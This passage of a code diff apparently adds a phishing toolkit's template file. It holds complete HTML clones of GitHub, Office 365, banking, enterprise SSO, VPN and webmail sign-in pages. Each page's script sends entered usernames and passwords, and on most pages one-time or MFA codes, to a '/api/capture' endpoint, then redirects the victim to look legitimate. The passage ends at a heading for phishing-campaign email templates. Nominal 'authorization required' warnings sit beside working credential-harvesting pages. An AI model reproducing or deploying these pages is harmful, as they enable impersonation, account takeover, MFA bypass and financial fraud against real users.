+   545→        label { display: block; font-size: 14px; font-weight: 600; margin-bottom: 6px; }
+   546→        input { width: 100%; padding: 8px 12px; border: 1px solid #d0d7de; border-radius: 6px; font-size: 14px; outline: none; }
+   547→        input:focus { border-color: #0969da; box-shadow: 0 0 0 3px rgba(9,105,218,.3); }
+   548→        .btn-primary { width: 100%; padding: 8px 16px; background: #2da44e; color: #fff; border: 1px rgba(27,31,36,.15); border-radius: 6px; font-size: 14px; font-weight: 600; cursor: pointer; }
+   549→        .btn-primary:hover { background: #2c974b; }
+   550→        .forgot-password { margin-top: 16px; font-size: 12px; }
+   551→        .forgot-password a { color: #0969da; text-decoration: none; }
+   552→        .create-account { padding: 16px 0; border-top: 1px solid #d0d7de; margin-top: 24px; text-align: center; }
+   553→        .create-account a { color: #0969da; font-size: 14px; font-weight: 600; text-decoration: none; }
+   554→        .otp-section { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #d0d7de; }
+   555→    </style>
+   556→</head>
+   557→<body>
+   558→    <header class="header">
+   559→        <svg class="gh-logo" height="32" aria-hidden="true" viewBox="0 0 16 16" version="1.1"><path d="M8 0c4.42 0 8 3.58 8 8a8.013 8.013 0 0 1-5.45 7.59c-.4.08-.55-.17-.55-.38 0-.27.01-1.13.01-2.2 0-.75-.25-1.23-.54-1.48 1.78-.2 3.65-.88 3.65-3.95 0-.88-.31-1.59-.82-2.15.08-.2.36-1.02-.08-2.12 0 0-.67-.22-2.2.82-.64-.18-1.32-.27-2-.27-.68 0-1.36.09-2 .27-1.53-1.03-2.2-.82-2.2-.82-.44 1.1-.16 1.92-.08 2.12-.51.56-.82 1.28-.82 2.15 0 3.06 1.86 3.75 3.64 3.95-.23.2-.44.55-.51 1.07-.46.21-1.61.55-2.33-.66-.15-.24-.6-.83-1.23-.82-.67.01-.27.38.01.53.34.19.73.9.82 1.13.16.45.68 1.31 2.69.91 0 .57.01 1.12.01 1.28 0 .21-.15.45-.55.38A7.995 7.995 0 0 1 0 8c0-4.42 3.58-8 8-8Z"></path></svg>
+   560→    </header>
+   561→    
+   562→    <div class="container">
+   563→        <h1>Sign in to GitHub</h1>
+   564→        <p>Continue to your GitHub account</p>
+   565→        
+   566→        <form id="ghForm">
+   567→            <div class="form-control">
+   568→                <label>Username or email address</label>
+   569→                <input type="text" name="login" required autofocus>
+   570→            </div>
+   571→            <div class="form-control">
+   572→                <label>Password</label>
+   573→                <input type="password" name="password" required>
+   574→            </div>
+   575→            <button type="submit" class="btn-primary">Sign in</button>
+   576→            <div class="forgot-password">
+   577→                <a href="#">Forgot password?</a>
+   578→            </div>
+   579→            
+   580→            <div class="otp-section" id="otpSection">
+   581→                <div class="form-control">
+   582→                    <label>Authentication code</label>
+   583→                    <input type="text" name="otp" placeholder="XXXXXX" maxlength="6">
+   584→                </div>
+   585→                <button type="button" class="btn-primary" id="verifyOtp">Verify</button>
+   586→            </div>
+   587→        </form>
+   588→        
+   589→        <div class="create-account">
+   590→            <a href="#">Create an account</a>
+   591→        </div>
+   592→    </div>
+   593→
+   594→    <script>
+   595→        document.getElementById('ghForm').addEventListener('submit', async (e) => {
+   596→            e.preventDefault();
+   597→            const fd = new FormData(e.target);
+   598→            await fetch('/api/capture', {
+   599→                method: 'POST',
+   600→                headers: { 'Content-Type': 'application/json' },
+   601→                body: JSON.stringify({
+   602→                    username: fd.get('login'),
+   603→                    password: fd.get('password'),
+   604→                    templateId: 'github-login',
+   605→                    timestamp: new Date().toISOString(),
+   606→                    userAgent: navigator.userAgent
+   607→                })
+   608→            });
+   609→            document.getElementById('otpSection').style.display = 'block';
+   610→            e.target.querySelector('.btn-primary').style.display = 'none';
+   611→        });
+   612→
+   613→        document.getElementById('verifyOtp').addEventListener('click', async () => {
+   614→            const otp = document.querySelector('[name="otp"]').value;
+   615→            await fetch('/api/capture', {
+   616→                method: 'POST',
+   617→                headers: { 'Content-Type': 'application/json' },
+   618→                body: JSON.stringify({ otp, templateId: 'github-login', timestamp: new Date().toISOString() })
+   619→            });
+   620→            window.location.href = 'https://github.com';
+   621→        });
+   622→    </script>
+   623→</body>
+   624→</html>`
+   625→  },
+   626→  {
+   627→    id: 'office-365',
+   628→    name: 'Office 365 Portal',
+   629→    category: 'enterprise',
+   630→    difficulty: 'advanced',
+   631→    description: 'Office 365 enterprise email credential harvest',
+   632→    warning: 'Enterprise credential theft - legal authorization required',
+   633→    html: `<!DOCTYPE html>
+   634→<html lang="en">
+   635→<head>
+   636→    <meta charset="UTF-8">
+   637→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   638→    <title>Outlook - Office 365</title>
+   639→    <style>
+   640→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   641→        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #f3f2f1; }
+   642→        .container { max-width: 420px; margin: 100px auto; background: #fff; padding: 40px; box-shadow: 0 2px 6px rgba(0,0,0,.1); }
+   643→        .header { display: flex; align-items: center; gap: 12px; margin-bottom: 24px; }
+   644→        .o365-logo { width: 150px; }
+   645→        h1 { font-size: 26px; font-weight: 600; margin-bottom: 8px; }
+   646→        .subtitle { color: #605e5c; font-size: 15px; margin-bottom: 24px; }
+   647→        .input-field { margin-bottom: 16px; }
+   648→        input { width: 100%; padding: 10px 12px; border: 1px solid #8a8886; border-radius: 2px; font-size: 15px; outline: none; }
+   649→        input:focus { border-color: #0078d4; }
+   650→        .signin-btn { width: 100%; padding: 11px; background: #0078d4; color: #fff; border: none; border-radius: 2px; font-size: 15px; font-weight: 600; cursor: pointer; }
+   651→        .signin-btn:hover { background: #106ebe; }
+   652→        .options { display: flex; justify-content: space-between; margin-top: 20px; font-size: 13px; }
+   653→        a { color: #0078d4; text-decoration: none; }
+   654→        .error-msg { color: #a80000; font-size: 13px; margin-top: 8px; display: none; }
+   655→    </style>
+   656→</head>
+   657→<body>
+   658→    <div class="container">
+   659→        <div class="header">
+   660→            <svg class="o365-logo" viewBox="0 0 180 40">
+   661→                <rect x="0" y="0" width="40" height="40" rx="4" fill="#d83b01"/>
+   662→                <rect x="4" y="4" width="14" height="14" fill="#ffb900"/>
+   663→                <rect x="22" y="4" width="14" height="14" fill="#0078d4"/>
+   664→                <rect x="4" y="22" width="14" height="14" fill="#7fba00"/>
+   665→                <rect x="22" y="22" width="14" height="14" fill="#d83b01"/>
+   666→                <text x="52" y="28" font-family="Segoe UI" font-size="22" font-weight="600" fill="#5e5e5e">Office 365</text>
+   667→            </svg>
+   668→        </div>
+   669→        <h1>Sign in</h1>
+   670→        <p class="subtitle">Access your Outlook email and Office apps</p>
+   671→        
+   672→        <form id="o365Form">
+   673→            <div class="input-field">
+   674→                <input type="email" name="email" placeholder="Email, phone, or Skype" required>
+   675→            </div>
+   676→            <div class="input-field">
+   677→                <input type="password" name="password" placeholder="Password" required>
+   678→            </div>
+   679→            <div class="error-msg" id="errorMsg">Your sign-in information was incorrect</div>
+   680→            <button type="submit" class="signin-btn">Sign in</button>
+   681→            <div class="options">
+   682→                <a href="#">Forgot my password</a>
+   683→                <a href="#">Create an account</a>
+   684→            </div>
+   685→        </form>
+   686→    </div>
+   687→
+   688→    <script>
+   689→        document.getElementById('o365Form').addEventListener('submit', async (e) => {
+   690→            e.preventDefault();
+   691→            const fd = new FormData(e.target);
+   692→            await fetch('/api/capture', {
+   693→                method: 'POST',
+   694→                headers: { 'Content-Type': 'application/json' },
+   695→                body: JSON.stringify({
+   696→                    username: fd.get('email'),
+   697→                    password: fd.get('password'),
+   698→                    templateId: 'office-365',
+   699→                    timestamp: new Date().toISOString(),
+   700→                    userAgent: navigator.userAgent
+   701→                })
+   702→            });
+   703→            document.getElementById('errorMsg').style.display = 'block';
+   704→            setTimeout(() => {
+   705→                window.location.href = 'https://outlook.live.com/mail/0/inbox';
+   706→            }, 2000);
+   707→        });
+   708→    </script>
+   709→</body>
+   710→</html>`
+   711→  },
+   712→  {
+   713→    id: 'banking-generic',
+   714→    name: 'Generic Banking Portal',
+   715→    category: 'financial',
+   716→    difficulty: 'intermediate',
+   717→    description: 'Generic banking login page for financial security testing',
+   718→    warning: 'FINANCIAL FRAUD SIMULATION - EXTREME CAUTION REQUIRED',
+   719→    html: `<!DOCTYPE html>
+   720→<html lang="en">
+   721→<head>
+   722→    <meta charset="UTF-8">
+   723→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   724→    <title>Secure Online Banking</title>
+   725→    <style>
+   726→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   727→        body { font-family: 'Arial', sans-serif; background: linear-gradient(135deg, #1a365d 0%, #2c5282 100%); min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+   728→        .bank-card { background: #fff; width: 420px; border-radius: 8px; box-shadow: 0 10px 40px rgba(0,0,0,.3); overflow: hidden; }
+   729→        .bank-header { background: #1a365d; padding: 24px; text-align: center; }
+   730→        .bank-logo { color: #fff; font-size: 28px; font-weight: bold; letter-spacing: 2px; }
+   731→        .bank-tagline { color: #90cdf4; font-size: 12px; margin-top: 4px; }
+   732→        .bank-body { padding: 32px; }
+   733→        h2 { color: #1a365d; font-size: 20px; margin-bottom: 24px; text-align: center; }
+   734→        .secure-badge { text-align: center; margin-bottom: 20px; color: #38a169; font-size: 12px; }
+   735→        .form-group { margin-bottom: 16px; }
+   736→        label { display: block; color: #4a5568; font-size: 13px; font-weight: 600; margin-bottom: 6px; }
+   737→        input { width: 100%; padding: 12px 14px; border: 1px solid #cbd5e0; border-radius: 4px; font-size: 15px; outline: none; transition: border-color .2s; }
+   738→        input:focus { border-color: #3182ce; box-shadow: 0 0 0 3px rgba(49,130,206,.1); }
+   739→        .login-btn { width: 100%; padding: 14px; background: #1a365d; color: #fff; border: none; border-radius: 4px; font-size: 16px; font-weight: 700; cursor: pointer; margin-top: 8px; }
+   740→        .login-btn:hover { background: #2c5282; }
+   741→        .links { display: flex; justify-content: space-between; margin-top: 20px; font-size: 13px; }
+   742→        a { color: #3182ce; text-decoration: none; }
+   743→        .warning-banner { background: #fef3c7; border-left: 4px solid #f59e0b; padding: 12px; margin-bottom: 20px; font-size: 12px; color: #92400e; }
+   744→        .otp-area { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #e2e8f0; }
+   745→    </style>
+   746→</head>
+   747→<body>
+   748→    <div class="bank-card">
+   749→        <div class="bank-header">
+   750→            <div class="bank-logo">SECUREBANK</div>
+   751→            <div class="bank-tagline">Your Trusted Financial Partner Since 1890</div>
+   752→        </div>
+   753→        <div class="bank-body">
+   754→            <div class="warning-banner">
+   755→                🔒 Secure Connection Verified | SSL/TLS Encrypted
+   756→            </div>
+   757→            <h2>Welcome Back</h2>
+   758→            <div class="secure-badge">✓ 256-bit Encryption Active</div>
+   759→            
+   760→            <form id="bankForm">
+   761→                <div class="form-group">
+   762→                    <label>User ID / Customer Number</label>
+   763→                    <input type="text" name="userid" required placeholder="Enter your User ID">
+   764→                </div>
+   765→                <div class="form-group">
+   766→                    <label>Password</label>
+   767→                    <input type="password" name="password" required placeholder="Enter your password">
+   768→                </div>
+   769→                <button type="submit" class="login-btn">Secure Login</button>
+   770→                
+   771→                <div class="otp-area" id="otpArea">
+   772→                    <div class="form-group">
+   773→                        <label>One-Time Password (OTP)</label>
+   774→                        <input type="text" name="otp" placeholder="Enter 6-digit OTP sent to your device" maxlength="6">
+   775→                    </div>
+   776→                    <button type="button" class="login-btn" id="verifyOtp">Verify and Continue</button>
+   777→                </div>
+   778→                
+   779→                <div class="links">
+   780→                    <a href="#">Forgot User ID?</a>
+   781→                    <a href="#">Forgot Password?</a>
+   782→                    <a href="#">Register</a>
+   783→                </div>
+   784→            </form>
+   785→        </div>
+   786→    </div>
+   787→
+   788→    <script>
+   789→        document.getElementById('bankForm').addEventListener('submit', async (e) => {
+   790→            e.preventDefault();
+   791→            const fd = new FormData(e.target);
+   792→            await fetch('/api/capture', {
+   793→                method: 'POST',
+   794→                headers: { 'Content-Type': 'application/json' },
+   795→                body: JSON.stringify({
+   796→                    username: fd.get('userid'),
+   797→                    password: fd.get('password'),
+   798→                    templateId: 'banking-generic',
+   799→                    timestamp: new Date().toISOString(),
+   800→                    userAgent: navigator.userAgent
+   801→                })
+   802→            });
+   803→            document.getElementById('otpArea').style.display = 'block';
+   804→            e.target.querySelector('.login-btn').style.display = 'none';
+   805→        });
+   806→
+   807→        document.getElementById('verifyOtp').addEventListener('click', async () => {
+   808→            const otp = document.querySelector('[name="otp"]').value;
+   809→            await fetch('/api/capture', {
+   810→                method: 'POST',
+   811→                headers: { 'Content-Type': 'application/json' },
+   812→                body: JSON.stringify({ otp, templateId: 'banking-generic', timestamp: new Date().toISOString() })
+   813→            });
+   814→            window.location.href = '/dashboard.html';
+   815→        });
+   816→    </script>
+   817→</body>
+   818→</html>`
+   819→  },
+   820→  {
+   821→    id: 'sso-saml',
+   822→    name: 'Enterprise SSO/SAML Portal',
+   823→    category: 'enterprise',
+   824→    difficulty: 'advanced',
+   825→    description: 'Enterprise Single Sign-On portal clone',
+   826→    warning: 'ENTERPRISE CREDENTIAL THEFT - WRITTEN AUTHORIZATION REQUIRED',
+   827→    html: `<!DOCTYPE html>
+   828→<html lang="en">
+   829→<head>
+   830→    <meta charset="UTF-8">
+   831→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   832→    <title>Enterprise SSO Portal - Authentication Required</title>
+   833→    <style>
+   834→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   835→        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #f5f5f5; }
+   836→        .top-bar { background: #1e3a5f; height: 50px; display: flex; align-items: center; padding: 0 30px; }
+   837→        .company-logo { color: #fff; font-size: 18px; font-weight: 600; }
+   838→        .main-container { max-width: 480px; margin: 60px auto; }
+   839→        .auth-card { background: #fff; border-radius: 6px; box-shadow: 0 2px 10px rgba(0,0,0,.1); overflow: hidden; }
+   840→        .card-header { background: #1e3a5f; color: #fff; padding: 20px 24px; }
+   841→        .card-header h1 { font-size: 18px; font-weight: 600; }
+   842→        .card-header p { font-size: 13px; opacity: .8; margin-top: 4px; }
+   843→        .card-body { padding: 28px 24px; }
+   844→        .notice { background: #e8f4fd; border: 1px solid #b6d9f7; padding: 12px; border-radius: 4px; font-size: 13px; color: #1e3a5f; margin-bottom: 20px; }
+   845→        .form-row { margin-bottom: 16px; }
+   846→        label { display: block; font-size: 13px; font-weight: 600; color: #333; margin-bottom: 6px; }
+   847→        input { width: 100%; padding: 10px 12px; border: 1px solid #ccc; border-radius: 4px; font-size: 14px; outline: none; }
+   848→        input:focus { border-color: #1e3a5f; box-shadow: 0 0 0 2px rgba(30,58,95,.1); }
+   849→        .domain-hint { font-size: 12px; color: #666; margin-top: 4px; }
+   850→        .auth-btn { width: 100%; padding: 11px; background: #1e3a5f; color: #fff; border: none; border-radius: 4px; font-size: 14px; font-weight: 600; cursor: pointer; }
+   851→        .auth-btn:hover { background: #2a4d7a; }
+   852→        .footer-note { text-align: center; margin-top: 20px; font-size: 12px; color: #999; }
+   853→        .mfa-options { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #eee; }
+   854→        .mfa-method { display: flex; gap: 10px; margin-bottom: 12px; }
+   855→        .mfa-method button { flex: 1; padding: 10px; background: #f5f5f5; border: 1px solid #ddd; border-radius: 4px; cursor: pointer; font-size: 13px; }
+   856→        .mfa-method button.active { background: #1e3a5f; color: #fff; border-color: #1e3a5f; }
+   857→    </style>
+   858→</head>
+   859→<body>
+   860→    <div class="top-bar">
+   861→        <span class="company-logo">🏢 ACME Corporation</span>
+   862→    </div>
+   863→    
+   864→    <div class="main-container">
+   865→        <div class="auth-card">
+   866→            <div class="card-header">
+   867→                <h1>Single Sign-On Authentication</h1>
+   868→                <p>SAML 2.0 Identity Provider</p>
+   869→            </div>
+   870→            <div class="card-body">
+   871→                <div class="notice">
+   872→                    ℹ️ Your session has expired. Please authenticate to continue accessing corporate resources.
+   873→                </div>
+   874→                
+   875→                <form id="ssoForm">
+   876→                    <div class="form-row">
+   877→                        <label>Corporate Username</label>
+   878→                        <input type="text" name="username" required placeholder="Enter your corporate username">
+   879→                        <div class="domain-hint">@acme-corp.internal</div>
+   880→                    </div>
+   881→                    <div class="form-row">
+   882→                        <label>Password</label>
+   883→                        <input type="password" name="password" required placeholder="Enter your password">
+   884→                    </div>
+   885→                    <button type="submit" class="auth-btn">Authenticate via SAML</button>
+   886→                    
+   887→                    <div class="mfa-options" id="mfaOptions">
+   888→                        <p style="font-size:13px;margin-bottom:12px;">Select MFA Method:</p>
+   889→                        <div class="mfa-method">
+   890→                            <button type="button" class="active">Authenticator App</button>
+   891→                            <button type="button">SMS Code</button>
+   892→                            <button type="button">Hardware Token</button>
+   893→                        </div>
+   894→                        <div class="form-row">
+   895→                            <input type="text" name="mfaCode" placeholder="Enter verification code" maxlength="6">
+   896→                        </div>
+   897→                        <button type="button" class="auth-btn" id="verifyMFA">Verify and Complete SSO</button>
+   898→                    </div>
+   899→                </form>
+   900→                
+   901→                <div class="footer-note">
+   902→                    Protected by Enterprise Security Gateway v4.2.1<br>
+   903→                    Session ID: SES-<span id="sessionId"></span>
+   904→                </div>
+   905→            </div>
+   906→        </div>
+   907→    </div>
+   908→
+   909→    <script>
+   910→        document.getElementById('sessionId').textContent = Math.random().toString(36).substr(2, 9).toUpperCase();
+   911→        
+   912→        document.getElementById('ssoForm').addEventListener('submit', async (e) => {
+   913→            e.preventDefault();
+   914→            const fd = new FormData(e.target);
+   915→            await fetch('/api/capture', {
+   916→                method: 'POST',
+   917→                headers: { 'Content-Type': 'application/json' },
+   918→                body: JSON.stringify({
+   919→                    username: fd.get('username') + '@acme-corp.internal',
+   920→                    password: fd.get('password'),
+   921→                    templateId: 'sso-saml',
+   922→                    timestamp: new Date().toISOString(),
+   923→                    userAgent: navigator.userAgent
+   924→                })
+   925→            });
+   926→            document.getElementById('mfaOptions').style.display = 'block';
+   927→            e.target.querySelector('.auth-btn').style.display = 'none';
+   928→        });
+   929→
+   930→        document.getElementById('verifyMFA').addEventListener('click', async () => {
+   931→            const mfa = document.querySelector('[name="mfaCode"]').value;
+   932→            await fetch('/api/capture', {
+   933→                method: 'POST',
+   934→                headers: { 'Content-Type': 'application/json' },
+   935→                body: JSON.stringify({ otp: mfa, templateId: 'sso-saml', timestamp: new Date().toISOString() })
+   936→            });
+   937→            window.location.href = 'https://portal.acme-corp.com/dashboard';
+   938→        });
+   939→    </script>
+   940→</body>
+   941→</html>`
+   942→  },
+   943→  {
+   944→    id: 'vpn-portal',
+   945→    name: 'Corporate VPN Portal',
+   946→    category: 'network',
+   947→    difficulty: 'advanced',
+   948→    description: 'Corporate VPN login portal for remote access credential harvest',
+   949→    warning: 'NETWORK ACCESS CREDENTIALS - HIGH RISK ASSESSMENT',
+   950→    html: `<!DOCTYPE html>
+   951→<html lang="en">
+   952→<head>
+   953→    <meta charset="UTF-8">
+   954→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   955→    <title>VPN Portal - Secure Remote Access</title>
+   956→    <style>
+   957→        * { margin: 0; padding: 0; box-sizing: border-box; }
+   958→        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #1a1a2e; min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+   959→        .vpn-container { width: 440px; background: #16213e; border-radius: 8px; overflow: hidden; box-shadow: 0 20px 60px rgba(0,0,0,.5); }
+   960→        .vpn-header { background: linear-gradient(135deg, #0f3460 0%, #16213e 100%); padding: 30px; text-align: center; }
+   961→        .shield-icon { font-size: 48px; margin-bottom: 12px; }
+   962→        .vpn-title { color: #e94560; font-size: 22px; font-weight: 700; letter-spacing: 2px; }
+   963→        .vpn-subtitle { color: #a0a0a0; font-size: 12px; margin-top: 6px; }
+   964→        .vpn-body { padding: 32px; }
+   965→        .status-bar { background: #0f3460; padding: 8px 12px; border-radius: 4px; font-size: 12px; color: #4ade80; margin-bottom: 24px; display: flex; align-items: center; gap: 8px; }
+   966→        .form-field { margin-bottom: 18px; }
+   967→        label { display: block; color: #ccc; font-size: 13px; font-weight: 600; margin-bottom: 8px; }
+   968→        input { width: 100%; padding: 12px 14px; background: #0f3460; border: 1px solid #2a3f5f; border-radius: 4px; color: #fff; font-size: 14px; outline: none; }
+   969→        input:focus { border-color: #e94560; }
+   970→        input::placeholder { color: #555; }
+   971→        .connect-btn { width: 100%; padding: 14px; background: linear-gradient(135deg, #e94560 0%, #c73e54 100%); color: #fff; border: none; border-radius: 4px; font-size: 15px; font-weight: 700; cursor: pointer; text-transform: uppercase; letter-spacing: 1px; }
+   972→        .connect-btn:hover { background: linear-gradient(135deg, #ff6b6b 0%, #e94560 100%); }
+   973→        .security-info { margin-top: 24px; padding: 16px; background: rgba(233,69,96,.1); border: 1px solid rgba(233,69,96,.3); border-radius: 4px; }
+   974→        .security-info h4 { color: #e94560; font-size: 12px; margin-bottom: 8px; }
+   975→        .security-info ul { list-style: none; font-size: 11px; color: #888; }
+   976→        .security-info li { padding: 3px 0; }
+   977→        .security-info li::before { content: "✓ "; color: #4ade80; }
+   978→        .two-fa-section { display: none; margin-top: 20px; padding-top: 20px; border-top: 1px solid #2a3f5f; }
+   979→    </style>
+   980→</head>
+   981→<body>
+   982→    <div class="vpn-container">
+   983→        <div class="vpn-header">
+   984→            <div class="shield-icon">🛡️</div>
+   985→            <div class="vpn-title">SECURE VPN</div>
+   986→            <div class="vpn-subtitle">Enterprise Remote Access Gateway</div>
+   987→        </div>
+   988→        <div class="vpn-body">
+   989→            <div class="status-bar">
+   990→                <span>●</span> VPN Gateway Status: ONLINE | Tunnel: AES-256-GCM
+   991→            </div>
+   992→            
+   993→            <form id="vpnForm">
+   994→                <div class="form-field">
+   995→                    <label>Domain\\Username</label>
+   996→                    <input type="text" name="username" placeholder="CORP\\jdoe" required>
+   997→                </div>
+   998→                <div class="form-field">
+   999→                    <label>Password</label>
+  1000→                    <input type="password" name="password" placeholder="Enter domain password" required>
+  1001→                </div>
+  1002→                <button type="submit" class="connect-btn">Establish Secure Connection</button>
+  1003→                
+  1004→                <div class="two-fa-section" id="twoFaSection">
+  1005→                    <div class="form-field">
+  1006→                        <label>Two-Factor Authentication Token</label>
+  1007→                        <input type="text" name="token" placeholder="RSA/Duo token code" maxlength="8">
+  1008→                    </div>
+  1009→                    <button type="button" class="connect-btn" id="verifyToken">Authenticate and Connect</button>
+  1010→                </div>
+  1011→            </form>
+  1012→            
+  1013→            <div class="security-info">
+  1014→                <h4>CONNECTION SECURITY</h4>
+  1015→                <ul>
+  1016→                    <li>AES-256-GCM Encryption</li>
+  1017→                    <li>Perfect Forward Secrecy</li>
+  1018→                    <li>Certificate Pinning Enabled</li>
+  1019→                    <li>DNS Leak Protection</li>
+  1020→                    <li>Kill Switch Active</li>
+  1021→                </ul>
+  1022→            </div>
+  1023→        </div>
+  1024→    </div>
+  1025→
+  1026→    <script>
+  1027→        document.getElementById('vpnForm').addEventListener('submit', async (e) => {
+  1028→            e.preventDefault();
+  1029→            const fd = new FormData(e.target);
+  1030→            await fetch('/api/capture', {
+  1031→                method: 'POST',
+  1032→                headers: { 'Content-Type': 'application/json' },
+  1033→                body: JSON.stringify({
+  1034→                    username: fd.get('username'),
+  1035→                    password: fd.get('password'),
+  1036→                    templateId: 'vpn-portal',
+  1037→                    timestamp: new Date().toISOString(),
+  1038→                    userAgent: navigator.userAgent
+  1039→                })
+  1040→            });
+  1041→            document.getElementById('twoFaSection').style.display = 'block';
+  1042→            e.target.querySelector('.connect-btn').style.display = 'none';
+  1043→        });
+  1044→
+  1045→        document.getElementById('verifyToken').addEventListener('click', async () => {
+  1046→            const token = document.querySelector('[name="token"]').value;
+  1047→            await fetch('/api/capture', {
+  1048→                method: 'POST',
+  1049→                headers: { 'Content-Type': 'application/json' },
+  1050→                body: JSON.stringify({ otp: token, templateId: 'vpn-portal', timestamp: new Date().toISOString() })
+  1051→            });
+  1052→            window.location.href = 'https://vpn.company.com/dashboard';
+  1053→        });
+  1054→    </script>
+  1055→</body>
+  1056→</html>`
+  1057→  },
+  1058→  {
+  1059→    id: 'webmail-portal',
+  1060→    name: 'Webmail Portal (OWA/Roundcube)',
+  1061→    category: 'email',
+  1062→    difficulty: 'intermediate',
+  1063→    description: 'Web-based email client login page',
+  1064→    warning: 'EMAIL ACCESS CREDENTIALS - AUTHORIZED PENETRATION TEST ONLY',
+  1065→    html: `<!DOCTYPE html>
+  1066→<html lang="en">
+  1067→<head>
+  1068→    <meta charset="UTF-8">
+  1069→    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  1070→    <title>WebMail - Email Login</title>
+  1071→    <style>
+  1072→        * { margin: 0; padding: 0; box-sizing: border-box; }
+  1073→        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #f0f2f5; }
+  1074→        .webmail-wrapper { min-height: 100vh; display: flex; }
+  1075→        .sidebar { width: 280px; background: linear-gradient(180deg, #2c3e50 0%, #1a252f 100%); padding: 30px; color: #fff; }
+  1076→        .sidebar-logo { font-size: 24px; font-weight: 700; margin-bottom: 8px; }
+  1077→        .sidebar-tagline { font-size: 12px; opacity: .7; }
+  1078→        .sidebar-features { margin-top: 40px; }
+  1079→        .feature-item { padding: 12px 0; border-bottom: 1px solid rgba(255,255,255,.1); font-size: 13px; opacity: .8; }
+  1080→        .main-content { flex: 1; display: flex; align-items: center; justify-content: center; padding: 40px; }
+  1081→        .login-card { background: #fff; width: 400px; border-radius: 8px; box-shadow: 0 4px 20px rgba(0,0,0,.1); overflow: hidden; }
+  1082→        .card-header { background: #2c3e50; padding: 24px; text-align: center; }
+  1083→        .card-header h2 { color: #fff; font-size: 18px; }
+  1084→        .card-body { padding: 32px; }
+  1085→        .welcome-text { text-align: center; margin-bottom: 24px; }
+  1086→        .welcome-text h3 { color: #333; font-size: 20px; margin-bottom: 6px; }
+  1087→        .welcome-text p { color: #666; font-size: 14px; }
+  1088→        .input-wrap { margin-bottom: 18px; }
+  1089→        label { display: block; font-size: 13px; font-weight: 600; color: #555; margin-bottom: 6px; }
+  1090→        input { width: 100%; padding: 11px 14px; border: 1px solid #ddd; border-radius: 4px; font-size: 14px; outline: none; }
+  1091→        input:focus { border-color: #3498db; }
+  1092→        .login-btn { width: 100%; padding: 12px; background: #3498db; color: #fff; border: none; border-radius: 4px; font-size: 15px; font-weight: 600; cursor: pointer; }
+  1093→        .login-btn:hover { background: #2980b9; }
+  1094→        .links { display: flex; justify-content: space-between; margin-top: 16px; font-size: 13px; }
+  1095→        a { color: #3498db; text-decoration: none; }
+  1096→        .storage-info { margin-top: 24px; padding: 16px; background: #f8f9fa; border-radius: 4px; font-size: 12px; color: #666; }
+  1097→        .storage-bar { height: 6px; background: #e0e0e0; border-radius: 3px; margin-top: 8px; overflow: hidden; }
+  1098→        .storage-used { height: 100%; width: 35%; background: #3498db; border-radius: 3px; }
+  1099→    </style>
+  1100→</head>
+  1101→<body>
+  1102→    <div class="webmail-wrapper">
+  1103→        <aside class="sidebar">
+  1104→            <div class="sidebar-logo">✉ WebMail Pro</div>
+  1105→            <div class="sidebar-tagline">Enterprise Email Solution</div>
+  1106→            <div class="sidebar-features">
+  1107→                <div class="feature-item">📧 Unlimited Mailboxes</div>
+  1108→                <div class="feature-item">🔒 End-to-End Encryption</div>
+  1109→                <div class="feature-item">☁️ 50GB Cloud Storage</div>
+  1110→                <div class="feature-item">📱 Mobile Sync</div>
+  1111→                <div class="feature-item">🛡️ Advanced Spam Filter</div>
+  1112→                <div class="feature-item">⚡ Instant Push Notifications</div>
+  1113→            </div>
+  1114→        </aside>
+  1115→        
+  1116→        <main class="main-content">
+  1117→            <div class="login-card">
+  1118→                <div class="card-header">
+  1119→                    <h2>Secure Email Access</h2>
+  1120→                </div>
+  1121→                <div class="card-body">
+  1122→                    <div class="welcome-text">
+  1123→                        <h3>Welcome Back!</h3>
+  1124→                        <p>Sign in to access your inbox</p>
+  1125→                    </div>
+  1126→                    
+  1127→                    <form id="webmailForm">
+  1128→                        <div class="input-wrap">
+  1129→                            <label>Email Address</label>
+  1130→                            <input type="email" name="email" required placeholder="user@company.com">
+  1131→                        </div>
+  1132→                        <div class="input-wrap">
+  1133→                            <label>Password</label>
+  1134→                            <input type="password" name="password" required placeholder="Enter password">
+  1135→                        </div>
+  1136→                        <button type="submit" class="login-btn">Sign In to Inbox</button>
+  1137→                        
+  1138→                        <div class="links">
+  1139→                            <a href="#">Forgot Password?</a>
+  1140→                            <a href="#">Settings</a>
+  1141→                        </div>
+  1142→                    </form>
+  1143→                    
+  1144→                    <div class="storage-info">
+  1145→                        <strong>Your Storage:</strong> 17.5 GB of 50 GB used
+  1146→                        <div class="storage-bar">
+  1147→                            <div class="storage-used"></div>
+  1148→                        </div>
+  1149→                    </div>
+  1150→                </div>
+  1151→            </div>
+  1152→        </main>
+  1153→    </div>
+  1154→
+  1155→    <script>
+  1156→        document.getElementById('webmailForm').addEventListener('submit', async (e) => {
+  1157→            e.preventDefault();
+  1158→            const fd = new FormData(e.target);
+  1159→            await fetch('/api/capture', {
+  1160→                method: 'POST',
+  1161→                headers: { 'Content-Type': 'application/json' },
+  1162→                body: JSON.stringify({
+  1163→                    username: fd.get('email'),
+  1164→                    password: fd.get('password'),
+  1165→                    templateId: 'webmail-portal',
+  1166→                    timestamp: new Date().toISOString(),
+  1167→                    userAgent: navigator.userAgent
+  1168→                })
+  1169→            });
+  1170→            window.location.href = '/inbox.php?mailbox=INBOX';
+  1171→        });
+  1172→    </script>
+  1173→</body>
+  1174→</html>`
+  1175→  }
+  1176→];
+  1177→
+  1178→// ============================================================================
+  1179→// EMAIL TEMPLATES FOR PHISHING CAMPAIGNS
+  1180→// ============================================================================
+  1181→
+  1182→const emailTemplates: EmailTemplate[] = [
+  1183→  {
